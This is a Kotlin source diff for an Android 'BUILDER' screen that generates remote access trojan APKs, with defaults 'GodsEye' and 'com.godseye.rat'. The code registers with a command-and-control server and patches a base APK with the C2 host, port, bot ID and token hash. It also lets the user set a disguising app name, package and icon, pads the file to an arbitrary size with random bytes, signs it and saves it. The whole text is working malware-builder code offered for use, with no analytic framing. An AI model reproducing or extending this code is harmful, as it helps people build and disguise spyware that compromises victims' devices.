+            layoutParams = LinearLayout.LayoutParams(
+                ViewGroup.LayoutParams.MATCH_PARENT, ViewGroup.LayoutParams.WRAP_CONTENT).apply {
+                setMargins(dp(20), dp(20), dp(20), dp(20))
+            }
+        }
+
+        fun label(s: String) = TextView(this).apply {
+            text = s; typeface = Typeface.MONOSPACE
+            setTextColor(Color.parseColor("#00ff41")); textSize = 10f
+            setPadding(0, dp(15), 0, dp(4))
+        }
+        fun field(hint: String, def: String = "") = EditText(this).apply {
+            this.hint = hint; setText(def); styleInput(this)
+        }
+
+        card.addView(TextView(this).apply {
+            text = "BUILDER"; typeface = Typeface.DEFAULT_BOLD
+            setTextColor(Color.parseColor("#00ff41")); textSize = 18f
+            letterSpacing = 0.1f; setPadding(0, 0, 0, dp(15))
+        })
+
+        card.addView(label("BOT ID"))
+        botF = field("Bot ID (blank = auto)")
+        card.addView(botF)
+
+        card.addView(label("APP NAME / PACKAGE"))
+        val row2 = LinearLayout(this).apply { orientation = LinearLayout.HORIZONTAL }
+        nameF = field("APK Name", "GodsEye").apply {
+            layoutParams = LinearLayout.LayoutParams(0, ViewGroup.LayoutParams.WRAP_CONTENT, 1f)
+                .apply { rightMargin = dp(8) }
+        }
+        pkgF = field("Package", "com.godseye.rat").apply {
+            layoutParams = LinearLayout.LayoutParams(0, ViewGroup.LayoutParams.WRAP_CONTENT, 1.5f)
+        }
+        row2.addView(nameF); row2.addView(pkgF); card.addView(row2)
+
+        // ── Size padding field ─────────────────────────────────────────
+        card.addView(label("TARGET APK SIZE MB  (0 = no padding)"))
+        sizeF = field("0", "0").apply {
+            inputType = InputType.TYPE_CLASS_NUMBER
+        }
+        card.addView(sizeF)
+
+        // ── Icon picker ────────────────────────────────────────────────
+        card.addView(label("APP ICON"))
+        iconBtn = Button(this).apply {
+            text = "◈ SELECT ICON"; typeface = Typeface.DEFAULT_BOLD
+            setTextColor(Color.parseColor("#00ff41")); background = bgOutline()
+            layoutParams = LinearLayout.LayoutParams(
+                ViewGroup.LayoutParams.MATCH_PARENT, dp(44)).apply { topMargin = dp(5) }
+        }
+        iconLabel = TextView(this).apply {
+            text = if (iconFile != null) "[+] using default icon" else "[no icon]"
+            typeface = Typeface.MONOSPACE; setTextColor(Color.parseColor("#2a5a2a"))
+            textSize = 10f; gravity = Gravity.CENTER; setPadding(0, dp(6), 0, 0)
+        }
+        card.addView(iconBtn); card.addView(iconLabel)
+
+        // ── Generate button ────────────────────────────────────────────
+        val genBtn = Button(this).apply {
+            text = "▶ GENERATE APK"; typeface = Typeface.DEFAULT_BOLD
+            setTextColor(Color.parseColor("#050805")); background = bgButton()
+            layoutParams = LinearLayout.LayoutParams(
+                ViewGroup.LayoutParams.MATCH_PARENT, dp(50)).apply { topMargin = dp(20) }
+        }
+        status = TextView(this).apply {
+            text = "[idle]"; typeface = Typeface.MONOSPACE
+            setTextColor(Color.parseColor("#7aff9a")); textSize = 11f
+            gravity = Gravity.CENTER; setPadding(0, dp(10), 0, 0)
+        }
+        card.addView(genBtn); card.addView(status)
+        scroll.addView(card); root.addView(scroll); setContentView(root)
+
+        iconBtn.setOnClickListener {
+            startActivityForResult(
+                Intent(Intent.ACTION_GET_CONTENT).apply { type = "image/*" }, PICK_ICON)
+        }
+
+        genBtn.setOnClickListener {
+            val bot    = botF.text.toString().trim().ifBlank { "bot-" + System.currentTimeMillis() }
+            val name   = nameF.text.toString().trim().ifBlank { "GodsEye" }
+            val pkg    = pkgF.text.toString().trim().ifBlank { "com.godseye.rat" }
+            val sizeMb = sizeF.text.toString().toLongOrNull()?.coerceIn(0L, 499L) ?: 0L
+
+            status.setTextColor(Color.parseColor("#7aff9a")); status.text = "[*] generating…"
+            genBtn.isEnabled = false
+
+            Thread {
+                try {
+                    val genId   = Identity.genId(this)
+                    val genTok  = Identity.genToken(this)
+                    val tokHash = Identity.sha256(genTok + "pwd")
+
+                    register(C2_HOST, C2_PORT, genId, genTok, "pwd")
+
+                    val iconSet = iconFile?.let {
+                        try { IconForge.renderSet(this, it) }
+                        catch (_: Throwable) { emptyMap() }
+                    } ?: emptyMap()
+
+                    log("[1/4] Loading base.apk…")
+                    val base = assets.open("base.apk").readBytes()
+                    log("      Loaded: ${base.size / 1024} KB")
+
+                    log("[2/4] Patching…")
+                    val spec = PatchSpec(
+                        c2Host    = C2_HOST,
+                        c2Port    = C2_PORT,
+                        botId     = bot,
+                        genId     = genId,
+                        tokenHash = tokHash,
+                        appLabel  = name,
+                        pkgName   = pkg,
+                        scheme    = "ws",
+                        iconSet   = iconSet
+                    )
+                    val patched = ApkPatcher.patch(base, spec, cacheDir)
+                    log("      Patched: ${patched.size / 1024} KB")
+
+                    // ── Size padding — written directly to file, no RAM allocation ──
+                    val unsigned = File(cacheDir, "unsigned.apk")
+                    FileOutputStream(unsigned).use { it.write(patched) }
+
+                    if (sizeMb > 0) {
+                        val targetBytes = sizeMb * 1024L * 1024L
+                        val current     = unsigned.length()
+                        if (current < targetBytes) {
+                            log("[PAD] Writing ${sizeMb}MB padding to file…")
+                            val needed = targetBytes - current
+                            RandomAccessFile(unsigned, "rw").use { raf ->
+                                raf.seek(current)
+                                // Write in 1MB chunks — never allocates more than 1MB at once
+                                val chunkSize = 1024 * 1024
+                                val chunk     = ByteArray(chunkSize)
+                                var written   = 0L
+                                var state     = System.nanoTime() or 1L
+                                while (written < needed) {
+                                    // Fill chunk with XorShift pseudo-random bytes
+                                    for (i in chunk.indices) {
+                                        state = state xor (state shl 13)
+                                        state = state xor (state ushr 7)
+                                        state = state xor (state shl 17)
+                                        chunk[i] = (state and 0xFF).toByte()
+                                    }
+                                    val toWrite = minOf(chunkSize.toLong(), needed - written).toInt()
+                                    raf.write(chunk, 0, toWrite)
+                                    written += toWrite
+                                }
+                            }
+                            log("      Padded: ${unsigned.length() / 1024 / 1024}MB")
+                        }
+                    }
+
+                    log("[3/4] Signing…")
+                    val signed = File(cacheDir, "signed.apk").apply { delete() }
+                    val ok     = try { Signer.sign(this, unsigned, signed) } catch (_: Throwable) { false }
+
+                    val finalApk = if (ok && signed.exists() && signed.length() > 0) {
+                        log("      Signed: ${signed.length() / 1024} KB")
+                        signed
+                    } else {
+                        log("      Sign failed — saving unsigned (will install with adb -r or unknown sources)")
+                        unsigned
+                    }
+
+                    log("[4/4] Saving to Downloads…")
+                    val dl = File(
+                        Environment.getExternalStoragePublicDirectory(Environment.DIRECTORY_DOWNLOADS),
+                        "$name.apk"
+                    )
+                    // Stream copy — no full file in RAM
+                    finalApk.inputStream().use { inp ->
+                        FileOutputStream(dl).use { out -> inp.copyTo(out, bufferSize = 1024 * 512) }
+                    }
+
+                    runOnUiThread {
+                        status.setTextColor(Color.parseColor("#00ff41"))
+                        status.text = "[+] SUCCESS\n${dl.absolutePath}\n${dl.length() / 1024 / 1024}MB"
+                        genBtn.isEnabled = true
+                    }
+                } catch (t: Throwable) {
+                    runOnUiThread {
+                        status.setTextColor(Color.parseColor("#ff0041"))
+                        status.text = "[!] fail: ${t.message}"
+                        genBtn.isEnabled = true
+                    }
+                }
+            }.start()
+        }
+    }
+
+    private fun log(msg: String) = runOnUiThread {
+        status.text = "${status.text}\n$msg"
+    }
+
+    override fun onActivityResult(req: Int, res: Int, data: Intent?) {
+        super.onActivityResult(req, res, data)
+        if (req == PICK_ICON && res == RESULT_OK) {
+            data?.data?.let { uri: Uri ->
+                try {
+                    val f = File(cacheDir, "icon.png")
+                    contentResolver.openInputStream(uri)?.use { i ->
+                        FileOutputStream(f).use { o -> i.copyTo(o) }
+                    }
+                    iconFile = f; iconLabel.text = "[+] icon loaded"
+                } catch (t: Throwable) { iconLabel.text = "[!] icon fail: ${t.message}" }
+            }
+        }
+    }
+
+    private fun register(host: String, port: Int, genId: String, token: String, pwd: String) {
+        try {
+            val conn = URL("http://$host:$port/api/generator/register")
+                .openConnection() as HttpURLConnection
+            conn.requestMethod = "POST"; conn.doOutput = true
+            conn.connectTimeout = 8_000; conn.readTimeout = 8_000
+            conn.setRequestProperty("content-type", "application/json")
+            conn.outputStream.use {
+                it.write("""{"gen_id":"$genId","token":"$token","pwd":"$pwd"}""".toByteArray())
+            }
+            conn.responseCode
+        } catch (_: Throwable) {}
     }
 }
